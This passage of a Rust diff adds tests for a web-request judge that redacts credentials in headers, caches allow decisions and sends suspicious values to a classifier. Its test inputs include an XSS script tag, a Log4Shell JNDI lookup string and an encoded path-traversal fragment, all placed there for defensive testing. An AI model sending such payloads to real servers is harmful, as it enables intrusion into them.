+            assert!(!state.contains(secret), "state shows {secret}: {state}");
+            assert!(!trace.contains(secret), "trace shows {secret}: {trace}");
+        }
+        assert!(state.contains("p'q"));
+    }
+
+    #[tokio::test]
+    async fn secret_query_pairs_in_a_url_header_reach_neither_a_state_nor_a_trace() {
+        use crate::state::REDACTED;
+        // The other pair of the same `Referer` still carries an injection, so Jev is asked about it.
+        let referers = [
+            "https://app.test/login?password=hunter2&note=%27",
+            "https://app.test/login?note=%27&api_token=hunter2#frag",
+            "https://app.test/login?pass%77ord=hunter2&note=%27",
+            "https://app.test/login?note=%27#access_token=hunter2",
+        ];
+        for referer in referers {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, "alice");
+            let headers = pairs(&[("referer", referer)]);
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert_eq!(fake.calls(), 1, "{referer}");
+            let state = fake.sent()[0].clone();
+            let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+            for text in [&state, &trace] {
+                assert!(!text.contains("hunter2"), "{referer} shown: {text}");
+            }
+            assert!(state.contains("header.referer"), "{state}");
+            assert!(state.contains(REDACTED), "{state}");
+            assert!(state.contains("note=%27"), "{state}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_cookie_named_like_the_session_cookie_in_another_case_is_judged() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "al'ice");
+        let headers = pairs(&[("cookie", "SID=al'ice; sid=<script>alert(1)</script>")]);
+        let request = RequestFacts {
+            headers: &headers,
+            ..get("/api/patients", None, Some("al'ice"), 1_000)
+        };
+        let verdict = judge.judge(&site, &request).await;
+        assert_eq!(fake.calls(), 1);
+        let state = fake.sent()[0].clone();
+        let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+        for text in [&state, &trace] {
+            assert!(!text.contains("al'ice"), "{text}");
+        }
+        assert!(state.contains("cookie.sid"), "{state}");
+        assert!(state.contains("<script>"), "{state}");
+    }
+
+    #[tokio::test]
+    async fn a_percent_encoded_credential_in_a_header_reaches_neither_a_state_nor_a_trace() {
+        use crate::state::REDACTED;
+        // The session credential repeated in a `Referer` that also carries an injection: the
+        // credential holds characters that a URL encodes, and the header holds it in any of the
+        // forms a client or a proxy may write it in.
+        let cases = [
+            ("abc+Zq9v7K2m", "abc%2BZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc%2bZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc%252BZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc+Zq9v7K2m"),
+            ("ab/c=Zq9v7K2m", "ab%2Fc%3DZq9v7K2m"),
+            ("ab/c=Zq9v7K2m", "ab%2fc%3dZq9v7K2m"),
+            ("a b+Zq9v7K2m", "a%20b%2BZq9v7K2m"),
+        ];
+        for (credential, encoded) in cases {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, credential);
+            let referer = format!("https://app.test/page?sid={encoded}&note=%27");
+            let headers = pairs(&[("referer", &referer), ("x-probe", "p'q")]);
+            let request = RequestFacts {
+                headers: &headers,
+                ..get("/api/patients", None, Some(credential), 1_000)
+            };
+            let verdict = judge.judge(&site, &request).await;
+            assert_eq!(fake.calls(), 1, "{encoded}");
+            let state = fake.sent()[0].clone();
+            let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+            for text in [&state, &trace] {
+                assert!(!text.contains("Zq9v7K2m"), "{encoded} shown: {text}");
+            }
+            // The header with the credential is shown redacted, and the other value is judged.
+            assert!(state.contains("header.referer"), "{state}");
+            assert!(state.contains(REDACTED), "{state}");
+            assert!(state.contains("p'q"), "{state}");
+        }
+    }
+
+    #[tokio::test]
+    async fn the_credential_header_of_a_site_is_not_read() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = SiteSpec::from_json(
+            r#"{"name":"emr","hosts":["emr.test"],"origin":"http://o:1","session":{"header":"X-Auth"},
+               "entries":["/login","/api/patients"]}"#,
+        )
+        .unwrap();
+        confirm(&judge, &site, "alice'1");
+        let headers = pairs(&[("x-auth", "alice'1")]);
+        let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(verdict.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn an_allowed_header_value_is_not_asked_again_in_the_session() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("cookie", "SID=alice; theme=\"dark\"")]);
+        let first = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(first.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 1);
+        // The same value on another request: it is no request value any more.
+        let other = RequestFacts {
+            headers: &headers,
+            ..get("/api/home", None, Some("alice"), 2_000)
+        };
+        let second = judge.judge(&site, &other).await;
+        assert_eq!(second.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 1);
+        // Another value of the same cookie is judged.
+        let changed = pairs(&[("cookie", "SID=alice; theme=\"light\"")]);
+        let third = judge
+            .judge(
+                &site,
+                &RequestFacts {
+                    headers: &changed,
+                    ..get("/api/home", None, Some("alice"), 3_000)
+                },
+            )
+            .await;
+        assert_eq!(third.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_cached_header_allow_is_not_used_once_the_allow_cache_is_off() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let cached = site("");
+        confirm(&judge, &cached, "alice");
+        let headers = pairs(&[("cookie", "SID=alice; theme=\"dark\"")]);
+        let request = |now| RequestFacts {
+            headers: &headers,
+            ..get("/api/home", None, Some("alice"), now)
+        };
+        judge.judge(&cached, &request(1_000)).await;
+        assert_eq!(fake.calls(), 1);
+        let second = judge.judge(&cached, &request(2_000)).await;
+        assert_eq!(second.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 1);
+        // The same site (and so the same session store) with the cache turned off: the entry the
+        // cache left behind is not unexpired-and-trusted, the value goes to Jev again.
+        let uncached = site(r#","advanced":{"allow_cache_minutes":0}"#);
+        let third = judge.judge(&uncached, &request(3_000)).await;
+        assert_eq!(third.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn the_request_cache_key_covers_the_header_values() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let first = pairs(&[("user-agent", "a'1")]);
+        let second = pairs(&[("user-agent", "a'2")]);
+        judge.judge(&site, &with_headers(&first, 1_000)).await;
+        assert_eq!(fake.calls(), 1);
+        // The same request with another header value is not the allowed one.
+        judge.judge(&site, &with_headers(&second, 2_000)).await;
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_refused_header_value_is_judged_again_on_every_request() {
+        let fake = FakeJev::new();
+        fake.answer("ALLOW", "ATTACK");
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("user-agent", "${jndi:ldap://x/a}")]);
+        for round in 1..=3_u64 {
+            let verdict = judge
+                .judge(&site, &with_headers(&headers, round * 1_000))
+                .await;
+            assert!(!verdict.forward);
+        }
+        assert_eq!(fake.calls(), 3);
+    }
+
+    #[tokio::test]
+    async fn a_header_value_with_encoded_special_characters_counts() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("x-note", "..%2f..%2fetc")]);
+        judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(fake.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_long_header_value_is_judged_in_pieces() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let long = format!("{}'", "a".repeat(1_500));
+        let headers = pairs(&[("x-long", long.as_str())]);
+        judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert!(fake.calls() >= 1);
+        assert!(
+            fake.sent()
+                .iter()
+                .any(|state| state.contains(r#""part":""#))
         );
     }
 }
